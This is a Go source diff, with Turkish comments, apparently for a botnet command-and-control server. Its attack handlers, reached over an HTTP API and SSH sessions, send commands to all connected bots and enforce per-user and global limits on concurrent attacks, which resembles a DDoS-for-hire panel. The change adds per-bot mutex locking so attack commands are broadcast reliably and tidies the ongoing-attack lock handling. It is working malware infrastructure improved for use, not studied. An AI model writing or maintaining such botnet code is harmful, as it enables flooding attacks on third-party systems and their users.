@@ -58,6 +58,7 @@ type User struct {
 type BotInfo struct {
 	Conn net.Conn
 	Arch string
+	Mu   sync.Mutex
 }
 
 type Method struct {
@@ -2844,10 +2845,12 @@ func handleAPIAttack(w http.ResponseWriter, r *http.Request) {
 	var deadBots []string
 	bots.Range(func(key, value interface{}) bool {
 		bot := value.(*BotInfo)
+		bot.Mu.Lock()
 		if _, err := bot.Conn.Write([]byte(cmd)); err != nil {
 			bot.Conn.Close()
 			deadBots = append(deadBots, key.(string))
 		}
+		bot.Mu.Unlock()
 		return true
 	})
 	for _, key := range deadBots {
@@ -2886,13 +2889,9 @@ func handleAPIAttack(w http.ResponseWriter, r *http.Request) {
 	}
 	usersMu.RUnlock()
 
-	// Global slot bilgisi
+	// Global slot bilgisi ve per-user concurrent kullanim
 	ongoingMu.RLock()
 	currentOngoing := len(ongoingAttacks)
-	ongoingMu.RUnlock()
-
-	// Per-user concurrent kullanim
-	ongoingMu.RLock()
 	userOngoing := 0
 	for _, oa := range ongoingAttacks {
 		if oa.Username == username {
@@ -4167,11 +4166,13 @@ func handleSSHSession(channel ssh.Channel, requests <-chan *ssh.Request, usernam
 				var deadBots []string
 				bots.Range(func(key, value interface{}) bool {
 					bot := value.(*BotInfo)
+					bot.Mu.Lock()
 					if _, err := bot.Conn.Write([]byte(cmd)); err != nil {
 						// (terminal log susturuldu)
 						bot.Conn.Close()
 						deadBots = append(deadBots, key.(string))
 					}
+					bot.Mu.Unlock()
 					return true
 				})
 				for _, key := range deadBots {
